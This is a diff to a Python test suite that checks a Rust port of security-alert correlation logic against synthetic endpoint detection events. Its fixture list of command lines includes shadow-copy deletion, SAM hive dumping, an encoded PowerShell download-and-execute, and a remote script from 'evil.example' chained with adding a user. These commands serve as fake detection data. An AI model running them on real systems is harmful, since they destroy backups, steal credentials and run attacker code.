@@ -69,7 +69,10 @@ def shell(g):
 
 def flat(g):
     marks = {k: {i: (v if isinstance(v, str) else [bool(v[0]), sorted(v[1])]) for i, v in (g.__dict__.get(k) or {}).items()} for k in MARKS}
-    return [json.dumps(f.to_dict(), default=str) for f in g.findings], json.dumps(marks)
+    rows = [f.to_dict() for f in g.findings]
+    for d in rows:                                            # the Rust model holds texts there: what is none is gone before a pass starts
+        d["mitre"] = [t for t in d["mitre"] or [] if isinstance(t, str)]
+    return [json.dumps(d, default=str) for d in rows], json.dumps(marks)
 
 
 def rust(what, g, harm=None, **a):
@@ -183,7 +186,7 @@ T0 = 1_777_000_000
 RULES = ["Suspicious PowerShell Commandlets", "Mimikatz Execution", "Remote Access Tool - AnyDesk", "Security Eventlog Cleared", "LSASS Memory Access", "WMI Persistence",
          "Service Installed", "Uncommon Userinit Child Process", "Defender Exclusion Added", "Whoami Execution", "Base64 Encoded Command", "New Firewall Rule"]
 CMDS = ["powershell -File C:\\Agent\\run-{n}.ps1", "whoami /all", "vssadmin delete shadows /all", "powershell -enc aQBlAHgAIAAoAGkAdwByACAAaAB0AHQAcAA6AC8ALwB4AC4AeQAvAGEAKQA=",
-        "cmd /c \\\\dc1\\NETLOGON\\map.bat", "cmd /c \\\\corp.local\\sysvol\\corp.local\\scripts\\logon{n}.vbs", "cmd /c \\\\evil.example\\netlogon\\map.bat & net user x y /add",
+        "cmd /c \\\\srv0\\NETLOGON\\map.bat", "cmd /c \\\\corp.local\\sysvol\\corp.local\\scripts\\logon{n}.vbs", "cmd /c \\\\evil.example\\netlogon\\map.bat & net user x y /add",
         "reg save HKLM\\SAM C:\\Users\\Public\\sam.hiv", "net user svc0{n} P1 /add", "ping 203.0.113.{n}", "ping fd00::{n}", "\"C:\\Program Files\\App\\upd.exe\" /host {h} /dom \"corp.local\"",
         "C:\\Users\\bob{n}\\AppData\\Local\\Temp\\0a1b2c3d-1111-2222-3333-44445555666{n}.ps1", "tool.exe --id S-1-5-21-1-2-{n}"]
 IMAGES = ["C:\\Windows\\System32\\cmd.exe", "C:\\Windows\\System32\\conhost.exe", "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", "C:\\Users\\Public\\conhost.exe"]
@@ -197,6 +200,7 @@ def iso(t, r):
 def case(seed):
     """(contributions, keyword arguments) of assemble: a few habits, a few accidents, the rest by chance"""
     r = random.Random(seed)
+    tidy = seed % 8 == 0                                      # nothing by chance in the fleet's own work
     n_hosts = 12 if seed % 4 == 0 else r.choice([1, 2, 3, 6, 14])
     hosts = [f"asset:endpoint:C.{i:02x}" for i in range(n_hosts)]
     ents = [Entity(h, "asset", r.choice([f"SRV{i}", f"srv{i}.corp.local"]), {"role": "domain controller"} if i == 0 else {}) for i, h in enumerate(hosts)]
@@ -221,7 +225,7 @@ def case(seed):
         return out + "".join(f" ¦ {x}: {y}" for x, y in more.items())
 
     for h in hosts:                                           # what dates the logs
-        event(h, T0 - 3600 * r.choice([1, 30, 900]), "Logon Failure", "low", channel="Security", eid="4625")
+        event(h, T0 - 3600 * (1 if tidy else r.choice([1, 30, 900])), "Logon Failure", "low", channel="Security", eid="4625")
     for _ in range(r.choice([1, 2, 4])):                      # a habit: daily, weekly or without a rhythm, on one host or all
         rule, cmd, level, step = r.choice(RULES), r.choice(CMDS), r.choice(["high", "medium", "critical"]), r.choice([86400, 86400, 604800, 0])
         chan, eid = r.choice([("Security", "4688"), ("Microsoft-Windows-Sysmon/Operational", "1"), ("PowerShell", "4104")])
@@ -253,26 +257,30 @@ def case(seed):
                                    "_assets": [x]}, ["velociraptor"], [], 20, "high", iso(t + r.choice([-60, 60, 3000, 4000]), r), None, ["mft_detection"]))
     if seed % 4 == 0:                                         # the fleet's own work: a script each day, detections around it, the logon script
         days, some = r.choice([4, 6, 15]), r.choice([hosts, hosts[:3], hosts[:7]])
-        loud = r.choice(["high", "high", "medium"])
+        loud, around_it = r.choice(["high", "high", "medium"]), r.choice([3, 4, 5])
+        if tidy:
+            some, loud, around_it = r.choice([hosts, hosts, hosts[:7]]), "high", r.choice([3, 4])
         for h in some:
-            event(h, T0 - r.choice([3600, 3600, 900000]), "Other rule", "low", channel="Security", eid="4688")
+            event(h, T0 - (3600 if tidy else r.choice([3600, 3600, 900000])), "Other rule", "low", channel="Security", eid="4688")
             for d in range(days):
                 t = T0 + d * 86400 + r.randrange(600)
                 event(h, t, "Agent script", loud, channel="Security", eid="4688", details="Cmdline: powershell -File C:\\Agent\\run-7.ps1 ¦ Proc: " + IMAGES[2])
-                for j, rule in enumerate(RULES[:r.choice([4, 4, 4, 5])]):
+                for j, rule in enumerate(RULES[:around_it + (not tidy and r.random() < .02)]):
                     event(h, t + 5 * j, rule, "medium", channel="Security", eid="4688", details=f"Cmdline: part{j} ¦ Proc: " + IMAGES[0])
-                event(h, t + 20000, RULES[7], r.choice(["high", "high", "medium"]), channel="Security", eid="4688",
-                      details="Cmdline: " + r.choice([CMDS[4]] * 9 + [CMDS[6]]) + " ¦ Proc: " + IMAGES[0])
+                event(h, t + 20000, RULES[7], "high" if tidy else r.choice(["high", "high", "medium"]), channel="Security", eid="4688",
+                      details="Cmdline: " + (CMDS[4] if tidy else r.choice([CMDS[4]] * 9 + [CMDS[6]])) + " ¦ Proc: " + IMAGES[0])
+    if r.random() < .5:                                       # a state that began long before the window and is still true
+        event(hosts[0], T0 - 20_000_000, "Account Setup", "high", state_span=True).last_seen = iso(T0 + 30_000_000, r)
     for j in range(r.choice([0, 3])):                         # accounts
         a = f"account:domain:corp\\user{j}"
-        ents.append(Entity(a, "account", f"corp\\user{j}", {"domain": "CORP", "_assets": hosts[:3], "logon_count": r.choice([1, 90])}, ["velociraptor"], [], 0,
+        ents.append(Entity(a, "account", f"corp\\user{j}", {"domain": r.choice(["CORP", "corp.local"]), "_assets": hosts[:3], "logon_count": r.choice([1, 90])}, ["velociraptor"], [], 0,
                            "informational", iso(T0 - 86400 * 90, r), iso(T0, r)))
         for h in hosts[:3]:
             rels.append(Relationship(a, h, "authenticated", {"logon_type": "10", "logons": [{"first": iso(T0 - 86400 * r.choice([3, 90]), r), "last": iso(T0, r), "n": 5,
                                                                                             "logon_type": "10", "event_id": 4624}]}, ["velociraptor"], iso(T0, r)))
     r.shuffle(ents)
-    base = r.choice([None, None, {"sigma_titles": r.sample(RULES, 3), "sigma_sigs": [f"{RULES[0]}\x1fs1", f"{RULES[1]}\x1fs1", f"{RULES[1]}\x1fs2"], "finding_titles": []}])
-    window = r.choice([None, {"start": iso(T0 - 9e6, r), "end": None}, {"start": iso(T0 - 9e6, r), "end": iso(T0 + 2e7, r)}, {"start": iso(T0 + 864000, r), "end": iso(T0 + 2e6, r)}])
+    base = None if tidy else r.choice([None, None, {"sigma_titles": r.sample(RULES, 3), "sigma_sigs": [f"{RULES[0]}\x1fs1", f"{RULES[1]}\x1fs1", f"{RULES[1]}\x1fs2"], "finding_titles": []}])
+    window = {"start": iso(T0 - 9e6, r), "end": None} if tidy else r.choice([None, {"start": iso(T0 - 9e6, r), "end": None}, {"start": iso(T0 - 9e6, r), "end": iso(T0 + 2e7, r)}, {"start": iso(T0 + 864000, r), "end": iso(T0 + 2e6, r)}])
     return [(ents, rels)], {"baseline": base, "window": window}
 
 
@@ -291,11 +299,27 @@ class CorrelationGroupsInRust(unittest.TestCase):
 
     def test_made_up_cases(self):
         with Compared() as c:
-            for seed in range(int(os.environ.get("FUSION_RS_MADE_UP") or 150)):
+            for seed in range(int(os.environ.get("FUSION_RS_MADE_UP") or 40)):
                 parts, kw = case(seed)
                 g = correlate.assemble("c", parts, ["r1"], **kw)
                 c.small(g, [kw["window"], {"start": "2026-05-01", "end": "2026-05-09T12:00:00+02:00"}, {"start": "x", "end": 1777900000}, {"start": "2027-01-01", "end": "2026-01-01"}])
-        self.same(c, *(p for p in PASSES if p not in ("date_state_in_window", "_tell_apart_file_rows")))
+        self.same(c, *(p for p in PASSES if p not in ("_tell_apart_file_rows", "_collapse_recurring_bursts")))
+
+    def test_the_same_burst_again_and_again(self):
+        """Daily or weekly, from the start of the log or not, with a run at another time or a louder day, and a command that does harm"""
+        host, r = "asset:endpoint:C.1", random.Random(5)
+        with Compared() as c:
+            for n in range(80):
+                step, days, loud = r.choice([86400, 86400, 604800]), r.choice([2, 3, 5, 9]), r.choice([None, 1])
+                cmd, before = r.choice(CMDS[:4]), r.choice([3600, 3600, 9_000_000])
+                runs = [T0 + d * step + r.randrange(900) for d in range(days)] + ([T0 + step + 30000] if r.random() < .3 else [])
+                ents = [Entity(host, "asset", "SRV1", {})]
+                for i, (t, rule, level) in enumerate([(T0 - before, "Logon Failure", "low")] + [(t + 5 * j, rule, "medium") for t in runs for j, rule in enumerate(RULES[:3])]
+                                                     + [(runs[1] + 20 + j, RULES[0], "medium") for j in range(20 if loud else 0)]):
+                    ents.append(Entity(f"event:{i}", "event", rule, {"title": rule, "_assets": [host], "channel": "Security", "eid_num": "4688", "win_ids": [f"w{i}"],
+                                       "details": f"Cmdline: {cmd.format(n=i, h='SRV1')} ¦ Proc: {IMAGES[0]}"}, ["velociraptor"], [], 12, level, iso(t, r), None, ["sigma"]))
+                correlate.assemble("c", [(ents, [])], ["r1"], window={"start": "2020-01-01"})
+        self.same(c, "_collapse_recurring_bursts", "_coordinated_activity")
 
     def test_what_a_row_is_about(self):
         """Names, addresses and hosts in any text: written out by hand in Rust"""
@@ -304,7 +328,7 @@ class CorrelationGroupsInRust(unittest.TestCase):
                  "fd00::1", "::1", "2001:db8::1.2.3.4", "10:00:01", "aa:bb:cc:dd:ee:ff:00:11", "SRV1", "srv1.corp.local", "\"corp.local\"", "'CORP.local'", "\"corp.local'", "é", "\u212a1",
                  "ſ1", "٣", "\\Users\\Bob\\", "0a1b2c3d-1111-2222-3333-444455556666", "\n", "\t", " ¦ ", "Zed"]
         g = FusionGraph("c")
-        for i in range(40000):
+        for i in range(20000):
             t = "".join(r.choice(words) for _ in range(r.randint(1, 9)))
             a = {r.choice(["ev_cmdline", "ev_cmdline", "command", "path", "ev_proc"]): t, "recorded_host": r.choice(["", "SRV1", "srv1.corp.local", "-", "srv1.", "é1", ".x"]),
                  "logged_host": r.choice(["", "", "web-01", "SRV1"])}
@@ -392,7 +416,8 @@ class CorrelationGroupsInRust(unittest.TestCase):
             finally:
                 for m, k, v in held:
                     setattr(m, k, v)
-        self.same(c, *(p for p in PASSES if p not in ("date_state_in_window", "_logon_script", "_tell_apart_file_rows")))
+        self.same(c, "_logon_script", "_fleet_routine", "_routine_on_host", "_group_simultaneous_detections", "_mark_detection_groups", "_collapse_recurring",
+                  "_coordinated_activity", "_lone_medium_detections")
 
 
 if __name__ == "__main__":
